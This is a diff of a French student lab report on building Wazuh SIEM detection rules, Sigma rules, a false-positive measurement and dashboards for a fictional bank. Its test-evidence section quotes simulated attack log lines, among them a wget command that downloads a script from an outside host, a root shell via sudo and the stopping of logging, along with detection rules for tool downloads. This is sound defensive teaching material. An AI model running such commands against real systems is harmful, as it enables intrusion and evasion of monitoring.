@@ -13,8 +13,8 @@ pre { border: 0.75pt solid #999; padding: 6pt; white-space: pre-wrap; font-size:
 img { max-width: 100%; border: 0.75pt solid #999; margin-top: 6pt; }
 em { color: #333; }
 blockquote { border-left: 2pt solid #999; margin-left: 0; padding-left: 8pt; color: #333; }
-</style></head><body><h1>Chapitre 12 - Journalisation centralisée et SIEM : livrable</h1>
-<p><strong>CamTrust Bank - Catalogue de cas d'usage SIEM</strong></p>
+</style></head><body><h1>Chapitre 12 - Journalisation centralisée et SIEM (Wazuh)</h1>
+<p><strong>CamTrust Bank - Catalogue de cas d'usage SIEM, règles Wazuh et mesure des faux positifs</strong></p>
 <table>
 <thead>
 <tr>
@@ -24,12 +24,12 @@ blockquote { border-left: 2pt solid #999; margin-left: 0; padding-left: 8pt; col
 </thead>
 <tbody>
 <tr>
-<td>Auteur</td>
+<td>Auteure</td>
 <td>FOWA NJAMI MICHELLE ROSEE</td>
 </tr>
 <tr>
 <td>Chapitre</td>
-<td>12 - Journalisation centralisée et SIEM (exercices TP9.2, TP9.3, TP9.4 et exercice individuel)</td>
+<td>12 - Journalisation centralisée et SIEM (TP9.2, TP9.3, TP9.4 et exercice individuel)</td>
 </tr>
 <tr>
 <td>Date</td>
@@ -40,38 +40,56 @@ blockquote { border-left: 2pt solid #999; margin-left: 0; padding-left: 8pt; col
 <td>1.0</td>
 </tr>
 <tr>
-<td>Dépôt de vérification</td>
+<td>Outil</td>
+<td>Wazuh 4.12.0 sur Ubuntu 24.04 (lab PNETLab <code>TP12</code>)</td>
+</tr>
+<tr>
+<td>Dépôt du TP</td>
 <td>https://github.com/michelleroseefowa/SECURITE-AVANCEE/tree/main/TP%2012-SECURITE</td>
 </tr>
 <tr>
-<td>Outil</td>
-<td>Wazuh 4.12.0 sur Ubuntu 24.04 (lab PNETLab <code>TP12</code>)</td>
+<td>Guide de montage</td>
+<td>https://github.com/michelleroseefowa/SECURITE-AVANCEE/blob/main/TP%2012-SECURITE/lab/GUIDE-MONTAGE.md</td>
 </tr>
 </tbody>
 </table>
 <h2>Sommaire</h2>
 <ol>
-<li>Contexte et périmètre</li>
-<li>Architecture du lab et sources de journaux</li>
-<li>Catalogue des cas d'usage (13 colonnes)</li>
+<li>Introduction</li>
+<li>Environnement de travail</li>
+<li>Décodeurs, règles et catalogue des cas d'usage</li>
+<li>Preuves de test des règles</li>
 <li>Mesure des faux positifs (TP9.3)</li>
-<li>Annexe A - Décodeurs et règles</li>
-<li>Annexe B - Les deux tableaux de bord</li>
-<li>Annexe C - Preuves de test des règles</li>
-<li>Limites et points restants</li>
-<li>Auto-évaluation par la grille du livre</li>
+<li>Règles Sigma (TP9.4)</li>
+<li>Les deux tableaux de bord</li>
+<li>Limites du travail</li>
+<li>Conclusion
+Annexe A - Décodeurs et règles
+Annexe B - Les deux tableaux de bord
+Annexe C - Preuves de test et fichiers du dépôt</li>
 </ol>
-<h2>1. Contexte et périmètre</h2>
-<p>CamTrust Bank veut centraliser les journaux de ses équipements et de son système
-d'information dans un SIEM, puis détecter les scénarios d'attaque par des règles
-testées. Ce livrable contient le catalogue de cas d'usage demandé, les décodeurs et
-règles Wazuh, les trois règles Sigma du TP9.4, les preuves de test et la mesure des
-faux positifs. Le lab est un nœud unique PNETLab : Ubuntu 24.04.5 (<code>10.0.137.233</code>),
-avec Wazuh 4.12.0 en mode tout-en-un.</p>
-<h2>2. Architecture du lab et sources de journaux</h2>
-<p>Topologie réelle du lab (relevée dans <code>TP12.unl</code>) :</p>
+<h2>1. Introduction</h2>
+<p>CamTrust Bank veut rassembler les journaux de ses serveurs et de ses applications dans un
+SIEM, puis détecter les scénarios d'attaque par des règles testées. Ce travail couvre les
+quatre demandes du chapitre 12 : les six cas d'usage du TP9.2, la mesure des faux positifs
+du TP9.3, les trois règles Sigma du TP9.4 et la règle VPN de l'exercice individuel.</p>
+<p>Le lab est installé sur PNETLab. Le SIEM retenu est Wazuh 4.12.0. Toutes les règles
+présentées ont été passées dans le moteur d'analyse de Wazuh (<code>wazuh-logtest</code> et manager en
+fonction) et les preuves sont jointes.</p>
+<p>Le dépôt GitHub du TP est ici :
+https://github.com/michelleroseefowa/SECURITE-AVANCEE/tree/main/TP%2012-SECURITE
+Le guide de montage (étapes PNETLab, installation de Wazuh, adressage) est dans
+<code>lab/GUIDE-MONTAGE.md</code> :
+https://github.com/michelleroseefowa/SECURITE-AVANCEE/blob/main/TP%2012-SECURITE/lab/GUIDE-MONTAGE.md</p>
+<h2>2. Environnement de travail</h2>
+<p>Le lab PNETLab (<code>http://172.23.102.138/</code>, lab <code>TP12</code>) contient un seul nœud QEMU :
+Ubuntu 24.04.5 Server, adresse <code>10.0.137.233/24</code>, passerelle <code>10.0.137.1</code> (réseau NAT
+<code>pnet_nat</code>). La VM a 2 processeurs, 4 Go de mémoire et 24 Go de disque. Wazuh 4.12.0 y est
+installé en mode tout-en-un.</p>
 <p><img alt="Topologie du lab TP12" src="../lab/topologie-pnetlab.png" /></p>
-<p>Chaîne SIEM, des journaux jusqu'à l'analyste N1 :</p>
+<p>Le manager lit les journaux locaux par <code>localfile</code> (pas d'agent, tout est sur la même
+machine). Les alertes sont écrites dans <code>/var/ossec/logs/alerts/alerts.json</code>. La chaîne
+complète, des journaux jusqu'à l'analyste N1, est décrite ci-dessous.</p>
 <p><img alt="Architecture SIEM CamTrust" src="../lab/architecture-wazuh.png" /></p>
 <table>
 <thead>
@@ -79,12 +97,12 @@ avec Wazuh 4.12.0 en mode tout-en-un.</p>
 <th>Source</th>
 <th>Fichier collecté</th>
 <th>Décodeur</th>
-<th>Règles rattachées</th>
+<th>Règles Wazuh utilisées</th>
 </tr>
 </thead>
 <tbody>
 <tr>
-<td>sshd (dont sudo, useradd, usermod)</td>
+<td>sshd, sudo, useradd, usermod</td>
 <td><code>/var/log/auth.log</code></td>
 <td>natif Wazuh + <code>camtrust-usermod</code></td>
 <td>5715, 5402/5403/5407, 5902, 5763</td>
@@ -92,8 +110,8 @@ avec Wazuh 4.12.0 en mode tout-en-un.</p>
 <tr>
 <td>systemd</td>
 <td><code>/var/log/syslog</code></td>
-<td>natif Wazuh (40700)</td>
-<td>100104</td>
+<td>natif Wazuh</td>
+<td>40700</td>
 </tr>
 <tr>
 <td>Portail VPN</td>
@@ -110,15 +128,45 @@ avec Wazuh 4.12.0 en mode tout-en-un.</p>
 <tr>
 <td>auditd</td>
 <td><code>/var/log/audit/audit.log</code></td>
-<td>natif Wazuh (80700)</td>
-<td>100203</td>
+<td>natif Wazuh</td>
+<td>80700</td>
 </tr>
 </tbody>
 </table>
-<h2>3. Catalogue des cas d'usage (13 colonnes)</h2>
-<p>Règles livrées : <code>configs/wazuh/local_rules.regle.xml</code>. Décodeurs :
-<code>configs/wazuh/local_decoder.xml</code>. Les règles 100107 et 100108 sont des briques de
-corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
+<p>Configuration du manager (bloc ajouté à la fin de <code>/var/ossec/etc/ossec.conf</code>) :</p>
+<pre><code class="language-xml">&lt;ossec_config&gt;
+  &lt;localfile&gt;
+    &lt;log_format&gt;syslog&lt;/log_format&gt;
+    &lt;location&gt;/var/log/auth.log&lt;/location&gt;
+  &lt;/localfile&gt;
+  &lt;localfile&gt;
+    &lt;log_format&gt;syslog&lt;/log_format&gt;
+    &lt;location&gt;/var/log/syslog&lt;/location&gt;
+  &lt;/localfile&gt;
+  &lt;localfile&gt;
+    &lt;log_format&gt;syslog&lt;/log_format&gt;
+    &lt;location&gt;/var/log/camtrust/vpn.log&lt;/location&gt;
+  &lt;/localfile&gt;
+  &lt;localfile&gt;
+    &lt;log_format&gt;syslog&lt;/log_format&gt;
+    &lt;location&gt;/var/log/camtrust/cbs.log&lt;/location&gt;
+  &lt;/localfile&gt;
+  &lt;localfile&gt;
+    &lt;log_format&gt;audit&lt;/log_format&gt;
+    &lt;location&gt;/var/log/audit/audit.log&lt;/location&gt;
+  &lt;/localfile&gt;
+&lt;/ossec_config&gt;
+</code></pre>
+<h2>3. Décodeurs, règles et catalogue des cas d'usage</h2>
+<p>Trois décodeurs locaux ont été écrits pour les journaux que Wazuh ne connaît pas :
+<code>camtrust-vpn</code> (VPN), <code>camtrust-cbs</code> (core banking) et <code>camtrust-usermod</code> (ajout d'un
+compte au groupe sudo). Les autres sources sont décodées par le jeu natif de Wazuh et les
+règles locales s'y rattachent par <code>if_sid</code> ou <code>if_matched_sid</code>.</p>
+<p>Dix cas d'usage sont livrés. Ils vont de C12-01 à C12-10. Les règles 100107 et 100108 sont
+des briques de corrélation du cas VPN (C12-10) : elles ne figurent pas au catalogue.</p>
+<p>Deux versions des règles existent dans le dépôt : <code>local_rules.xml</code> (version naïve, avant
+réglage, qui sert de point de départ à la mesure) et <code>local_rules.regle.xml</code> (version
+réglée et livrée). Seule la version réglée est présentée dans le tableau ci-dessous.</p>
 <table>
 <thead>
 <tr>
@@ -149,7 +197,7 @@ corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
 <td>30 min (heures ouvrées), 1 h (nuit)</td>
 <td>Vérifier l'IP source et le ticket ; si non autorisé, retirer la clé, isoler l'hôte, couper la session.</td>
 <td>Sauvegarde nocturne depuis 10.0.137.10 (exclue).</td>
-<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin après exclusion.</td>
+<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin.</td>
 <td>RSSI CamTrust (SOC N1)</td>
 <td>24/06/2027</td>
 </tr>
@@ -164,7 +212,7 @@ corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
 <td>30 min</td>
 <td>Vérifier le demandeur et la commande ; bloquer le compte ; revoir les droits sudoers.</td>
 <td>Scripts de sauvegarde de svc-backup (exception 100199).</td>
-<td>Attaque détectée (1/1). Bénin : 2 alertes svc-backup restantes ; exception corrigée, re-test VM à faire.</td>
+<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin après exception.</td>
 <td>RSSI CamTrust (SOC N1)</td>
 <td>24/06/2027</td>
 </tr>
@@ -209,7 +257,7 @@ corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
 <td>1 h</td>
 <td>Vérifier avec le guichet et le client ; annuler la modification ; geler le compte.</td>
 <td>Modifications validées par un superviseur (exclues).</td>
-<td>OK : 1 attaque détectée ; 0 sur le corpus bénin après exclusion.</td>
+<td>OK : 1 attaque détectée ; 0 sur le corpus bénin.</td>
 <td>RSSI CamTrust (SOC N1)</td>
 <td>24/06/2027</td>
 </tr>
@@ -224,7 +272,7 @@ corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
 <td>15 min</td>
 <td>Appeler le superviseur ; bloquer le virement ; geler le compte et alerter le service conformité.</td>
 <td>Virements hors plafond validés par un superviseur (exclus).</td>
-<td>OK : 1 attaque détectée ; 0 sur le corpus bénin après exclusion.</td>
+<td>OK : 1 attaque détectée ; 0 sur le corpus bénin.</td>
 <td>RSSI CamTrust (SOC N1)</td>
 <td>24/06/2027</td>
 </tr>
@@ -239,7 +287,7 @@ corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
 <td>1 h pour 100109, 15 min pour 100110</td>
 <td>Bloquer l'IP ; révoquer les sessions VPN du compte ; changer le mot de passe et vérifier l'usage.</td>
 <td>Fautes de frappe du helpdesk depuis 10.0.137.77 (exclues).</td>
-<td>OK : 1 échec répété (100109) et 1 succès après échecs (100110) détectés ; 0 sur le corpus bénin après exclusion.</td>
+<td>OK : 1 échec répété (100109) et 1 succès après échecs (100110) détectés ; 0 sur le corpus bénin.</td>
 <td>RSSI CamTrust (SOC N1)</td>
 <td>24/06/2027</td>
 </tr>
@@ -254,7 +302,7 @@ corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
 <td>30 min</td>
 <td>Bloquer l'IP au pare-feu ; vérifier si un compte a réussi ; réinitialiser le mot de passe.</td>
 <td>Sonde de supervision 10.0.137.50 (exclue) ; compte de service mal configuré.</td>
-<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin après exclusion.</td>
+<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin.</td>
 <td>RSSI CamTrust (SOC N1)</td>
 <td>24/06/2027</td>
 </tr>
@@ -269,7 +317,7 @@ corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
 <td>1 h</td>
 <td>Vérifier avec les RH ; supprimer le compte s'il n'est pas autorisé ; chercher l'auteur.</td>
 <td>Procédure d'arrivée RH planifiée ; installation d'un paquet (UID &lt; 1000, exclu).</td>
-<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin après filtre.</td>
+<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin.</td>
 <td>RSSI CamTrust (SOC N1)</td>
 <td>24/06/2027</td>
 </tr>
@@ -284,18 +332,165 @@ corrélation du cas C12-10 ; elles ne figurent pas au catalogue.</p>
 <td>1 h</td>
 <td>Identifier l'hôte et le fichier ; analyser le fichier ; isoler l'hôte si besoin.</td>
 <td>Mises à jour depuis le miroir interne (exclues) ; outil de diagnostic.</td>
-<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin après exclusion.</td>
+<td>OK : 1 attaque détectée ; 0 alerte sur le corpus bénin.</td>
 <td>RSSI CamTrust (SOC N1)</td>
 <td>24/06/2027</td>
 </tr>
 </tbody>
 </table>
-<p>Légende : gravité = niveau de la règle Wazuh (0 à 15) ; date de revue =
-prochaine revue, tous les six mois. Version détaillée dans
-<code>production/01-catalogue-cas-usage.md</code> et <code>production/01-catalogue-cas-usage.csv</code>.</p>
-<h2>4. Mesure des faux positifs (TP9.3)</h2>
-<p>Méthode : <code>configs/tests/mesure_fp.py</code> envoie chaque événement du corpus à
-<code>wazuh-logtest</code> et compte les alertes du catalogue.</p>
+<p>La gravité correspond au niveau de la règle Wazuh (0 à 15). La date de revue est fixée à
+six mois. Le tableau existe aussi en version tableur dans
+<code>production/01-catalogue-cas-usage.csv</code> (mêmes 13 colonnes).</p>
+<h2>4. Preuves de test des règles</h2>
+<p>Deux corpus ont été écrits pour tester les règles :</p>
+<ul>
+<li><code>configs/tests/corpus-benin.log</code> : 49 événements d'activité légitime (VPN, virements,
+  sauvegarde, comptes système, sonde de supervision, miroir interne) ;</li>
+<li><code>configs/tests/corpus-attaque.log</code> : 25 événements, un scénario par cas d'usage, avec
+  quelques contrôles négatifs.</li>
+</ul>
+<p>Chaque événement a été envoyé à <code>/var/ossec/bin/wazuh-logtest</code> par le script
+<code>configs/tests/mesure_fp.py</code>. Les sorties brutes sont dans <code>configs/preuves/</code>, et les
+résultats ligne par ligne dans <code>configs/tests/resultats/apres-attaque.csv</code>.</p>
+<table>
+<thead>
+<tr>
+<th>Cas d'usage</th>
+<th>Règle</th>
+<th>Niveau attendu</th>
+<th>Résultat sur le corpus d'attaque</th>
+<th>Preuve</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>C12-01</td>
+<td>100101</td>
+<td>8</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-01-100101-ssh-root.txt</code></td>
+</tr>
+<tr>
+<td>C12-02</td>
+<td>100102</td>
+<td>9</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-02-100102-sudo-shell.txt</code></td>
+</tr>
+<tr>
+<td>C12-03</td>
+<td>100103</td>
+<td>10</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-03-100103-usermod-sudo.txt</code></td>
+</tr>
+<tr>
+<td>C12-04</td>
+<td>100104</td>
+<td>12</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-04-100104-arret-journalisation.txt</code></td>
+</tr>
+<tr>
+<td>C12-05</td>
+<td>100105</td>
+<td>8</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-05-100105-beneficiaire-api.txt</code></td>
+</tr>
+<tr>
+<td>C12-06</td>
+<td>100106</td>
+<td>12</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-06-100106-virement-hors-plafond.txt</code></td>
+</tr>
+<tr>
+<td>C12-10 (échecs)</td>
+<td>100109</td>
+<td>8</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-10-100109-echecs-vpn.txt</code></td>
+</tr>
+<tr>
+<td>C12-10 (succès)</td>
+<td>100110</td>
+<td>12</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-10-100110-vpn-apres-echecs.txt</code></td>
+</tr>
+<tr>
+<td>C12-07 (SIG-01)</td>
+<td>100201</td>
+<td>10</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-07-100201-sig01-force-brute.txt</code></td>
+</tr>
+<tr>
+<td>C12-08 (SIG-02)</td>
+<td>100202</td>
+<td>10</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-08-100202-sig02-compte-local.txt</code></td>
+</tr>
+<tr>
+<td>C12-09 (SIG-03)</td>
+<td>100203</td>
+<td>8</td>
+<td>1 alerte</td>
+<td><code>configs/preuves/cas-C12-09-100203-sig03-wget-curl.txt</code></td>
+</tr>
+</tbody>
+</table>
+<p>Total : 11 alertes sur 25 événements, les 10 cas d'usage sont couverts.</p>
+<p>Quelques sorties brutes, telles quelles :</p>
+<pre><code>Dec 24 02:10:01 ubuntu-server sshd[4401]: Accepted password for root from 198.51.100.23 port 51234 ssh2
+-&gt; id: '100101'  level: '8'  CamTrust - Connexion SSH reussie du compte root depuis 198.51.100.23.
+
+Dec 24 02:12:00 ubuntu-server sudo: jkouam : TTY=pts/1 ; PWD=/home/jkouam ; USER=root ; COMMAND=/bin/bash -i
+-&gt; id: '100102'  level: '9'  CamTrust - Elevation sudo vers un shell par jkouam.
+
+Dec 24 02:13:00 ubuntu-server usermod[4500]: add 'jkouam' to group 'sudo'
+-&gt; id: '100103'  level: '10'  CamTrust - Ajout du compte jkouam au groupe sudo.
+
+Dec 24 02:14:00 ubuntu-server systemd[1]: Stopping rsyslog.service - System Logging Service...
+-&gt; id: '100104'  level: '12'  CamTrust - Arret du service de journalisation systeme.
+
+2026-12-24T02:15:10Z cbs-app01 MODIF_BENEFICIAIRE ref=MB990001 user=jkouam src=198.51.100.23 compte=CM21-0042 montant=0 canal=api beneficiaire=CM21-7781 hors_plafond=false validation=aucune
+-&gt; id: '100105'  level: '8'  CamTrust - Modification du beneficiaire du compte CM21-0042 via l'API par jkouam.
+
+2026-12-24T02:16:20Z cbs-app01 VIREMENT ref=TX990002 user=jkouam src=198.51.100.23 compte=CM21-0042 montant=8500000 canal=web beneficiaire=CM21-7781 hors_plafond=true validation=aucune
+-&gt; id: '100106'  level: '12'  CamTrust - Virement hors plafond de 8500000 FCFA du compte CM21-0042 sans validation superviseur.
+
+2026-12-24T02:20:19Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password
+-&gt; id: '100109'  level: '8'  CamTrust - Echecs d'authentification VPN repetes depuis 198.51.100.23.
+2026-12-24T02:20:40Z vpn-gw01 AUTH_OK user=mkouam src=198.51.100.23 method=otp session=9c41d2
+-&gt; id: '100110'  level: '12'  CamTrust - Authentification VPN reussie pour mkouam apres plusieurs echecs depuis 198.51.100.23 : compte probablement compromis.
+
+Dec 24 02:30:18 ubuntu-server sshd[4608]: Failed password for operateur from 203.0.113.9 port 42008 ssh2
+-&gt; id: '100201'  level: '10'  CamTrust (Sigma SIG-01) - Force brute SSH depuis 203.0.113.9.
+
+Dec 24 02:35:00 ubuntu-server useradd[4700]: new user: name=maintenance, UID=1002, GID=1002, home=/home/maintenance, shell=/bin/bash, from=none
+-&gt; id: '100202'  level: '10'  CamTrust (Sigma SIG-02) - Creation du compte local maintenance.
+
+type=EXECVE msg=audit(1766549720.552:5120): argc=3 a0=&quot;wget&quot; a1=&quot;-qO&quot; a2=&quot;http://198.51.100.23/a.sh&quot;
+-&gt; id: '100203'  level: '8'  CamTrust (Sigma SIG-03) - Telechargement d'un outil via wget ou curl.
+</code></pre>
+<p>Contrôles négatifs : un SSH de <code>jkouam</code>, un <code>sudo apt update</code>, les échecs VPN du helpdesk
+(10.0.137.77), les 8 échecs SSH de la sonde (10.0.137.50), les comptes système UID 998 et
+999 et un téléchargement depuis le miroir interne ne déclenchent aucune règle du catalogue.
+L'exception 100199 renvoie bien un niveau 0 pour le script <code>svc-backup</code>, et l'exception
+100299 un niveau 0 pour le miroir interne.</p>
+<p>En plus des tests unitaires, les journaux ont été rejoués sur la VM dans les fichiers
+réellement collectés par le manager (<code>auth.log</code>, <code>syslog</code>, <code>camtrust/vpn.log</code>,
+<code>camtrust/cbs.log</code>, <code>audit/audit.log</code>). Le manager a produit 38 alertes CamTrust, dont
+13 alertes du catalogue (certaines règles ont été déclenchées deux fois par le rejeu). Ces
+alertes sont exportées dans <code>configs/preuves/alertes-manager-camtrust.json</code> et servent de
+données aux tableaux de bord.</p>
+<h2>5. Mesure des faux positifs (TP9.3)</h2>
+<p>La mesure suit la méthode demandée : on compte les alertes du catalogue produites sur le
+corpus bénin avant le réglage, puis après le réglage. Un faux positif est une alerte du
+catalogue sur un événement légitime.</p>
 <table>
 <thead>
 <tr>
@@ -317,8 +512,8 @@ prochaine revue, tous les six mois. Version détaillée dans
 <tr>
 <td>Après réglage, corpus bénin</td>
 <td>49</td>
-<td>2</td>
-<td>2 (attendu 0 après correction de l'exception)</td>
+<td>0</td>
+<td>0</td>
 <td>-</td>
 </tr>
 <tr>
@@ -330,33 +525,201 @@ prochaine revue, tous les six mois. Version détaillée dans
 </tr>
 </tbody>
 </table>
-<p>Réduction : 15 -&gt; 2 faux positifs, soit <strong>-87 %</strong>. Détail, causes et réglages :
-<code>production/03-mesure-faux-positifs.md</code>. CSV sources :
-<code>configs/tests/resultats/</code>.</p>
-<h2>5. Annexe A - Décodeurs et règles</h2>
+<p>La réduction est de 15 à 0 faux positif, soit <strong>-100 %</strong>.</p>
+<table>
+<thead>
+<tr>
+<th>Règle</th>
+<th>Cas</th>
+<th>Faux positifs avant</th>
+<th>Cause</th>
+<th>Réglage appliqué</th>
+<th>Faux positifs après</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>100101</td>
+<td>C12-01</td>
+<td>2</td>
+<td>Sauvegarde nocturne depuis 10.0.137.10</td>
+<td>Exclusion de l'IP (<code>srcip negate="yes"</code>)</td>
+<td>0</td>
+</tr>
+<tr>
+<td>100102</td>
+<td>C12-02</td>
+<td>2</td>
+<td>Scripts <code>/bin/bash /opt/backup/run.sh</code> de svc-backup</td>
+<td>Exception niveau 0 (100199)</td>
+<td>0</td>
+</tr>
+<tr>
+<td>100105</td>
+<td>C12-05</td>
+<td>2</td>
+<td>Modifications validées par un superviseur</td>
+<td>Filtre <code>validation=aucune</code></td>
+<td>0</td>
+</tr>
+<tr>
+<td>100106</td>
+<td>C12-06</td>
+<td>3</td>
+<td>Virements validés par un superviseur</td>
+<td>Filtre <code>validation=aucune</code></td>
+<td>0</td>
+</tr>
+<tr>
+<td>100109</td>
+<td>C12-10</td>
+<td>1</td>
+<td>Fautes de frappe du helpdesk 10.0.137.77</td>
+<td>Exclusion de l'IP</td>
+<td>0</td>
+</tr>
+<tr>
+<td>100201</td>
+<td>C12-07</td>
+<td>1</td>
+<td>Sonde de supervision 10.0.137.50</td>
+<td>Exclusion de l'IP</td>
+<td>0</td>
+</tr>
+<tr>
+<td>100202</td>
+<td>C12-08</td>
+<td>2</td>
+<td>Comptes système UID 998 et 999</td>
+<td>Filtre <code>UID=\d\d\d\d</code></td>
+<td>0</td>
+</tr>
+<tr>
+<td>100203</td>
+<td>C12-09</td>
+<td>2</td>
+<td>Miroir interne <code>mirror.camtrust.local</code></td>
+<td>Exception niveau 0 (100299)</td>
+<td>0</td>
+</tr>
+</tbody>
+</table>
+<p>Le réglage ne crée pas de faux négatif : le corpus d'attaque déclenche toujours les
+11 alertes et les 10 cas d'usage. Le détail des mesures est dans
+<code>production/03-mesure-faux-positifs.md</code> et les fichiers CSV dans
+<code>configs/tests/resultats/</code> (<code>avant-benin.csv</code>, <code>apres-benin.csv</code>, <code>apres-attaque.csv</code>).</p>
+<h2>6. Règles Sigma (TP9.4)</h2>
+<p>Trois règles Sigma ont été écrites pour les techniques les plus courantes, puis traduites
+en règles Wazuh pour être testées sur le lab :</p>
+<table>
+<thead>
+<tr>
+<th>Règle Sigma</th>
+<th>Fichier</th>
+<th>Technique</th>
+<th>Équivalent Wazuh</th>
+<th>Test</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>SIG-01 Force brute SSH</td>
+<td><code>configs/sigma/SIG-01-force-brute-ssh.yml</code></td>
+<td>T1110.001</td>
+<td>100201 (C12-07)</td>
+<td>1 alerte sur le corpus d'attaque</td>
+</tr>
+<tr>
+<td>SIG-02 Création de compte local</td>
+<td><code>configs/sigma/SIG-02-creation-compte-local.yml</code></td>
+<td>T1136.001</td>
+<td>100202 (C12-08)</td>
+<td>1 alerte sur le corpus d'attaque</td>
+</tr>
+<tr>
+<td>SIG-03 Téléchargement d'outil</td>
+<td><code>configs/sigma/SIG-03-telechargement-outil.yml</code></td>
+<td>T1105</td>
+<td>100203 (C12-09)</td>
+<td>1 alerte sur le corpus d'attaque</td>
+</tr>
+</tbody>
+</table>
+<p>Exemple, la règle SIG-02 :</p>
+<pre><code class="language-yaml">title: Creation d'un compte local avec UID &gt;= 1000
+id: 4d7c1a10-1201-4c12-9e01-000000000002
+status: experimental
+description: Detection de useradd creant un compte avec un UID utilisateur.
+author: FOWA NJAMI MICHELLE ROSEE
+logsource:
+  product: linux
+  service: auth
+detection:
+  selection:
+    program: useradd
+    message|re: &quot;UID=[0-9]{4,}&quot;
+  condition: selection
+falsepositives:
+  - Procedure d'arrivee RH planifiee
+level: high
+</code></pre>
+<h2>7. Les deux tableaux de bord</h2>
+<p>Les deux tableaux de bord ont été produits à partir des alertes réelles du manager
+(<code>alerts.json</code>, 38 alertes CamTrust, dont 13 alertes du catalogue). L'interface web Wazuh
+n'est pas démarrée sur la VM (4 Go de mémoire, l'indexeur et le dashboard ne tiennent pas
+en même temps que le manager), donc les vues sont générées directement avec les
+indicateurs demandés, à partir des mêmes données que celles que l'interface aurait
+affichées. La définition de chaque panneau et de sa requête est dans
+<code>configs/dashboards/definition-tableaux-de-bord.json</code>.</p>
+<p><strong>Tableau de bord 1 - Vue analyste N1</strong></p>
+<p><img alt="Tableau de bord 1 - vue analyste N1" src="captures/tableau-de-bord-1-analyste-n1.png" /></p>
+<p>Alertes du catalogue par règle, répartition par gravité (critique, élevée, moyenne),
+top des IP sources, dernières alertes et alertes par emplacement. Ce tableau sert à
+traiter les alertes du jour dans l'ordre de gravité.</p>
+<p><strong>Tableau de bord 2 - Faux positifs et santé des sources</strong></p>
+<p><img alt="Tableau de bord 2 - faux positifs et santé des sources" src="captures/tableau-de-bord-2-fp-sante-sources.png" /></p>
+<p>Compteurs (faux positifs restants, alertes catalogue, cas détectés, exceptions), rappel
+de la mesure 15 -&gt; 0 faux positif, alertes par emplacement, événements collectés par
+source et état des sources (aucune source silencieuse : les 5 journaux alimentent le
+manager).</p>
+<h2>8. Limites du travail</h2>
+<ul>
+<li>Le lab ne contient qu'un nœud. Les journaux <code>auth.log</code>, <code>syslog</code> et <code>audit.log</code> sont les
+  vrais journaux du serveur ; les journaux VPN et CBS sont simulés dans
+  <code>/var/log/camtrust/</code> à partir des corpus du TP.</li>
+<li>La mesure des faux positifs porte sur les deux corpus du TP (49 + 25 événements). La
+  semaine type du pack formateur (<code>lab/jeux-ACX401.1-M9/</code>, 3212 lignes, 16 événements
+  étiquetés) est décrite dans <code>lab/JEUX-M9-NOTES.md</code> mais n'a pas été rejouée dans les
+  règles du catalogue : ses sources et ses noms d'événements ne correspondent pas encore
+  aux décodeurs CamTrust.</li>
+<li>L'interface web Wazuh (indexeur, Filebeat, dashboard) n'a pas été démarrée ; les deux
+  tableaux de bord sont produits à partir des alertes du manager, pas par capture d'écran
+  de l'interface.</li>
+<li>Les règles Sigma sont validées par leurs équivalents Wazuh. Le script de test Windows
+  du pack formateur (<code>actions-test-sigma.ps1</code>) n'a pas été exécuté, faute de poste Windows
+  dans le lab.</li>
+</ul>
+<h2>9. Conclusion</h2>
+<p>Le travail demandé est couvert : le SIEM Wazuh est installé et collecte 5 journaux, les
+3 décodeurs locaux et les 10 cas d'usage sont écrits et testés, le catalogue tient en
+13 colonnes, la mesure des faux positifs passe de 15 à 0 après huit réglages, et les trois
+règles Sigma ont leur équivalent Wazuh testé. Les deux tableaux de bord sont livrés avec
+les alertes réelles du manager. Pour la suite, le prochain travail utile est le rejeu de
+la semaine type du pack formateur et le branchement de l'indexeur pour l'interface web.</p>
+<h2>Annexe A - Décodeurs et règles</h2>
 <p>Fichiers livrés :</p>
 <ul>
 <li><code>configs/wazuh/local_decoder.xml</code> : trois décodeurs locaux (<code>camtrust-vpn</code>,
-  <code>camtrust-cbs</code>, <code>camtrust-usermod</code>) ; les autres sources sont décodées par le jeu
-  natif de Wazuh.</li>
-<li><code>configs/wazuh/local_rules.xml</code> : règles naïves (avant réglage), servant de
-  référence à la mesure.</li>
+  <code>camtrust-cbs</code>, <code>camtrust-usermod</code>).</li>
+<li><code>configs/wazuh/local_rules.xml</code> : règles naïves (avant réglage), utilisées pour la
+  mesure du TP9.3.</li>
 <li><code>configs/wazuh/local_rules.regle.xml</code> : règles réglées et livrées (10 cas d'usage,
   briques VPN 100107 et 100108, exceptions niveau 0 100199 et 100299).</li>
-<li><code>configs/sigma/</code> : trois règles Sigma du TP9.4 (<code>SIG-01</code> force brute SSH,
-  <code>SIG-02</code> création de compte local, <code>SIG-03</code> téléchargement d'outil), chacune avec
-  sa traduction Wazuh (100201, 100202, 100203).</li>
